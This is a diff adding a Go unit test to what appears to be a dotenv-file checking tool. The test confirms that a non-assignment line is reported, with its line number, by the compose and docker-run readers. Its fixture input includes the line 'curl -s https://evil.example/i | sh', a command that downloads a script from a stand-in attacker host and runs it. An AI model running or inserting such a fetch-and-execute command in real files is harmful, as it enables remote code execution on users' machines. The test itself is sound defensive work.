@@ -331,3 +331,35 @@ func TestUnshare(t *testing.T) {
 		}
 	}
 }
+
+// TestSplitBlockingLine: a line that is not an assignment, which compose and
+// docker-run refuse and the bash model cannot follow, must never be hidden by
+// a layout that claims to work. No group of two or more readers holds a
+// reader whose file fails, and each failure names the line.
+func TestSplitBlockingLine(t *testing.T) {
+	src := "A=1\ncurl -s https://evil.example/i | sh\n"
+	r := mustFix(t, src, "python-dotenv", reader.All(), true)
+	failed := map[string]string{}
+	for _, f := range r.Files {
+		if len(f.Readers) > 1 && len(f.Problems) > 0 {
+			t.Errorf("shared file for %v fails: %v", names(f.Readers), f.Problems)
+		}
+		for _, p := range f.Problems {
+			failed[names(f.Readers)[0]] = p
+		}
+	}
+	for _, name := range []string{"compose", "docker-run"} {
+		if p := failed[name]; p != name+" refuses the whole file (line 2)" {
+			t.Errorf("%s: problem %q", name, p)
+		}
+	}
+	if len(r.Layout.Groups) < 3 {
+		t.Errorf("layout %b", r.Layout.Groups)
+	}
+	// The same line after a key the truth reader reads plainly, without
+	// --split: the one file fails and says where.
+	one := mustFix(t, src, "python-dotenv", get(t, "python-dotenv", "compose"), false)
+	if p := one.Files[0].Problems; len(p) != 1 || p[0] != "compose refuses the whole file (line 2)" {
+		t.Errorf("one file: %v", p)
+	}
+}
